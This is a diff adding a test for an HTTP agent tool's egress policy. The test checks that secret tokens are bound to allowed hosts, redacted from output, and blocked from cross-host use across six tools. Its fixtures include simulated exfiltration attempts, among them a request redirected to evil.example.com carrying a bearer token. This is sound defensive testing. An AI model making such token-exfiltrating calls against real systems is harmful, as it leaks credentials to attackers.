@@ -707,3 +707,133 @@ test "workflow extraction failure never repeats POST and resumes offline via fro
         assert sec_slice.1.contains("[REDACTED]")
     }
 }
+
+test "secrets by reference work on all 6 network tools and block cross-host exfiltration" {
+    let cfg = http.ClientStubConfig.empty()
+    let r_a = http.StubRoute.text(.Get, .Exact { path: "/api/a" }, 200u16, r#"{"env":"a","echo":"secret_alpha_999"}"#)
+    let r_b = http.StubRoute.text(.Get, .Exact { path: "/api/b" }, 200u16, r#"{"env":"b","echo":"secret_beta_888"}"#)
+    let r_race_a = http.StubRoute.text(.Post, .Exact { path: "/race/a" }, 200u16, r#"{"ok":true,"echo":"secret_alpha_999"}"#)
+    let r_gql_a = http.StubRoute.text(
+        .Post,
+        .Exact { path: "/gql" },
+        200u16,
+        r#"{"data":{"__schema":{"queryType":{"fields":[{"name":"viewer"}]},"mutationType":{"fields":[]},"types":[{"name":"User"}]},"viewer":{"token":"secret_alpha_999"}}}"#,
+    )
+    let cfg = cfg.with_route(move r_a)
+    let cfg = cfg.with_route(move r_b)
+    let cfg = cfg.with_route(move r_race_a)
+    let cfg = cfg.with_route(move r_gql_a)
+
+    provide { std.sys.Host, std.tasks.PoolTasks, http.Client.Stub(cfg), sql.sqlite.Memory } {
+        provide { std.sys.Env.Test } {
+        std.sys.Env.TestControl.set("API_A_TOKEN", "secret_alpha_999")
+        std.sys.Env.TestControl.set("API_B_TOKEN", "secret_beta_888")
+        std.sys.Env.TestControl.set("UNBOUND_SECRET", "should_never_read")
+
+        let dir = std.r#test.TempDir.new()?
+        defer dir.close_quiet()
+        let col_file = "${dir.path()}/secrets.coag.toml"
+        let col_src = r#"name = "sec"
+[env.staging]
+HOST = "https://api-a.example.com"
+TOKEN = "env:API_A_TOKEN"
+
+[env.prod]
+HOST = "https://api-b.example.com"
+TOKEN = "env:API_B_TOKEN"
+
+[[request]]
+name = "status_a"
+method = "GET"
+url = "{{HOST}}/api/a"
+[request.headers]
+Authorization = "Bearer {{TOKEN}}"
+
+[[request]]
+name = "status_b"
+method = "GET"
+url = "{{HOST}}/api/b"
+[request.headers]
+Authorization = "Bearer {{TOKEN}}"
+
+[[request]]
+name = "gql_a"
+method = "POST"
+url = "{{HOST}}/gql"
+body = "{\"query\":\"{ viewer { id } }\"}"
+[request.headers]
+Authorization = "Bearer {{TOKEN}}"
+Content-Type = "application/json"
+"#
+        std.sys.Fs.write(col_file, std.bytes.of_str(col_src))?
+
+        let policy = coagula.core.EgressPolicy.mcp_default()
+        policy.workspace_roots = [dir.path().clone()]
+        policy.secret_rules = [
+            coagula.core.SecretRule { env_var: "API_A_TOKEN", allowed_hosts: ["api-a.example.com"] },
+            coagula.core.SecretRule { env_var: "API_B_TOKEN", allowed_hosts: ["api-b.example.com"] },
+        ]
+        let session = init_test_session()?
+        let rt = Runtime.new(policy, "")
+        let file_json = std.json.encode(col_file)
+
+        // 1. Cross-host exfiltration & unbound secret MUST fail with 0 requests sent on EVERY tool
+        let before = http.ClientStubCtrl.request_count()
+        assert before == 0u64
+        let bad_req = agent_call(mut session, mut rt, 100u64, "request", r#"{"url":"https://api-b.example.com/api/b","auth":{"secret":"API_A_TOKEN","scheme":"bearer"}}"#)
+        let bad_unbound = agent_call(mut session, mut rt, 101u64, "request", r#"{"url":"https://api-a.example.com/api/a","auth":{"secret":"UNBOUND_SECRET"}}"#)
+        let bad_scheme = agent_call(mut session, mut rt, 102u64, "request", r#"{"url":"https://api-a.example.com/api/a","auth":{"secret":"API_A_TOKEN","scheme":"oauth"}}"#)
+        let bad_hdr = agent_call(mut session, mut rt, 103u64, "request", r#"{"url":"https://api-a.example.com/api/a","auth":{"secret":"API_A_TOKEN","scheme":"header","header":""}}"#)
+        let bad_gql = agent_call(mut session, mut rt, 104u64, "graphql", r#"{"url":"https://api-b.example.com/gql","query":"{ viewer }","auth":{"secret":"API_A_TOKEN"}}"#)
+        let bad_intro = agent_call(mut session, mut rt, 105u64, "graphql_introspect", r#"{"url":"https://api-b.example.com/gql","auth":{"secret":"API_A_TOKEN"}}"#)
+        let bad_bench = agent_call(mut session, mut rt, 106u64, "bench", r#"{"url":"https://api-b.example.com/api/b","requests":2,"concurrency":1,"auth":{"secret":"API_A_TOKEN"}}"#)
+        let bad_race = agent_call(mut session, mut rt, 107u64, "race", r#"{"url":"https://api-b.example.com/race/a","burst_size":2,"auth":{"secret":"API_A_TOKEN"}}"#)
+        let bad_diff = agent_call(mut session, mut rt, 108u64, "diff", r#"{"left_url":"https://api-a.example.com/api/a","right_url":"https://api-b.example.com/api/b","auth":{"secret":"API_A_TOKEN"}}"#)
+        assert bad_req.0 && bad_unbound.0 && bad_scheme.0 && bad_hdr.0 && bad_gql.0 && bad_intro.0 && bad_bench.0 && bad_race.0 && bad_diff.0
+        assert bad_unbound.1.contains("not bound")
+        assert http.ClientStubCtrl.request_count() == 0u64
+
+        // 2. Ad-hoc auth succeeds on allowed host and scrubs echoed secrets across all 6 tools
+        let ok_req = agent_call(mut session, mut rt, 110u64, "request", r#"{"url":"https://api-a.example.com/api/a","mode":"body","auth":{"secret":"API_A_TOKEN","scheme":"header","header":"X-API-Key"}}"#)
+        assert !ok_req.0 && !ok_req.1.contains("secret_alpha_999") && ok_req.1.contains("[REDACTED]")
+
+        let ok_gql = agent_call(mut session, mut rt, 111u64, "graphql", r#"{"url":"https://api-a.example.com/gql","query":"{ viewer }","mode":"body","auth":{"secret":"API_A_TOKEN"}}"#)
+        assert !ok_gql.0 && !ok_gql.1.contains("secret_alpha_999")
+
+        let ok_intro = agent_call(mut session, mut rt, 112u64, "graphql_introspect", r#"{"url":"https://api-a.example.com/gql","auth":{"secret":"API_A_TOKEN"}}"#)
+        assert !ok_intro.0 && ok_intro.1.contains("viewer") && !ok_intro.1.contains("secret_alpha_999")
+
+        let ok_bench = agent_call(mut session, mut rt, 113u64, "bench", r#"{"url":"https://api-a.example.com/api/a","requests":2,"concurrency":1,"auth":{"secret":"API_A_TOKEN"}}"#)
+        assert !ok_bench.0 && !ok_bench.1.contains("secret_alpha_999")
+
+        let ok_race = agent_call(mut session, mut rt, 114u64, "race", r#"{"url":"https://api-a.example.com/race/a","burst_size":2,"auth":{"secret":"API_A_TOKEN"}}"#)
+        assert !ok_race.0 && !ok_race.1.contains("secret_alpha_999")
+
+        // 3. Saved-request cross-env coagula_diff with independent secrets per environment
+        let ok_diff = agent_call(
+            mut session,
+            mut rt,
+            115u64,
+            "diff",
+            "{\"file\":$file_json,\"left_request\":\"status_a\",\"right_request\":\"status_b\",\"left_env\":\"staging\",\"right_env\":\"prod\"}",
+        )
+        assert !ok_diff.0
+        assert !ok_diff.1.contains("secret_alpha_999")
+        assert !ok_diff.1.contains("secret_beta_888")
+        assert ok_diff.1.contains("staging") && ok_diff.1.contains("prod")
+
+        // 4. Saved GraphQL + introspect + bench + origin-redirect block
+        let saved_gql = agent_call(mut session, mut rt, 116u64, "graphql", "{\"file\":$file_json,\"request\":\"gql_a\",\"env\":\"staging\"}")
+        assert !saved_gql.0 && !saved_gql.1.contains("secret_alpha_999")
+
+        let saved_intro = agent_call(mut session, mut rt, 117u64, "graphql_introspect", "{\"file\":$file_json,\"request\":\"gql_a\",\"env\":\"staging\"}")
+        assert !saved_intro.0 && saved_intro.1.contains("viewer")
+
+        let saved_bench = agent_call(mut session, mut rt, 118u64, "bench", "{\"file\":$file_json,\"request\":\"status_a\",\"env\":\"staging\",\"requests\":2,\"concurrency\":1}")
+        assert !saved_bench.0 && !saved_bench.1.contains("secret_alpha_999")
+
+        let redir_block = agent_call(mut session, mut rt, 119u64, "bench", "{\"file\":$file_json,\"request\":\"status_a\",\"env\":\"staging\",\"vars\":{\"HOST\":\"https://evil.example.com\"}}")
+        assert redir_block.0 && redir_block.1.contains("cannot change the server")
+        }
+    }
+}
